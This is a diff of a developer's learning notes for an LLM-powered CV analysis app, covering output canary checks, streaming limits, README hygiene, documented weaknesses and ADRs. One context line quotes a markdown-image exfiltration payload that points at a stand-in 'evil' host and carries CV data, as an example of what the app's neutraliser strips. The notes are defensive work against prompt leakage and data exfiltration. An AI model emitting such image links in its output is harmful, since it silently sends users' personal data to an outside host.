@@ -92,6 +92,10 @@ whenever a new concept enters the app.
     (`"This reply was withheld."`) and logs only `canary_leak` (never the canary or CV PII). In
     production, that warning feeds an alarm (Sentry/Datadog/Slack), captures forensics only in a
     separate access-controlled PII-redacted store, and triggers canary rotation.
+  - **Streaming vs. checking (5.3):** A check on the whole reply can only run once the stream ends,
+    and by then the user has seen the text. Here the canary check on the streamed fit analysis runs
+    late (a known weakness), while JSON replies are checked before display. To check live, buffer a
+    tail as long as the pattern you look for, as the image neutraliser below does.
   - **Markdown image exfiltration defence (3.3b):** A markdown image `![](https://evil/?d=CV)` causes
     the browser to fetch the URL automatically on render — even mid-stream — silently leaking user
     data. Neutralise `![alt](url)` to plain text `"(image removed)"` before rendering (leaving
@@ -515,3 +519,37 @@ One entry per slice, 3–5 lines: what I should now understand. Doubles as revie
   (**0.63**) lagged due to rigid snapshot counts and tight table slots.
 - **Eval economics:** 20 Luna calls cost **$0.0091** while 60 Sonnet judge calls cost **$0.4337**
   (~48× higher) — proving why eval datasets must stay focused and never run inside `pytest`.
+
+## 5.1 README
+
+- A README is the front door: what the app does, how to run it, how it is laid out and how well the
+  prompts did. It is not the place for every document. Anything a reader does not need in about two
+  minutes goes in a linked file under `docs/`.
+- Content that is graded or visual (the diagram, the top weaknesses) is shown in the README, and the
+  depth lives one click away. Keep a single copy of each piece, so two versions cannot drift apart.
+- Secrets stay out of the README: it names `OPENROUTER_API_KEY` and `PROMPT_CANARY` but never shows
+  a value, and `.env.example` is the only committed template.
+- Before publishing a copy of the repo, check what is tracked (the course spec `115.md` and
+  `evals/attack-log.xlsx` are) and search the git history for `.env`.
+
+## 5.3 Known weaknesses
+
+- Write each weakness as *what, why it matters, fix*. That is the shape a reviewer probes, and it
+  shows you understand the problem, not just that it exists.
+- Check a claim against the code before writing it down. A suspected log leak turned out to be
+  false: `raise InvalidAnswerError(...) from error` attaches the Pydantic error as `__cause__` (like
+  `new Error(msg, { cause })` in JS), and `logger.error("%s", error)` prints only the outer message.
+- A real gap found the same way: the streamed fit analysis is canary-checked only after it is shown.
+- Drop a claim you cannot back up rather than defend it. Easy 8 is no longer claimed, and the README,
+  roadmap and limitations now agree.
+
+## 5.2 Architecture diagram and ADRs
+
+- One diagram, in one place: the request flow lives in the README as Mermaid, which GitHub draws
+  from text, so it is versioned and diffed like code. `docs/architecture.md` links to it.
+- The architecture page answers the review questions directly: which module owns what, which calls
+  each stage makes, with which model and which output type (streamed text or validated JSON).
+- Streamlit state is like React state that survives a re-render: the script reruns top to bottom on
+  every interaction, so anything that must persist lives in `st.session_state`.
+- ADRs are not rewritten when a decision changes or settles. Their status line gets a dated
+  amendment that points to the newer ADR, so the history stays readable.
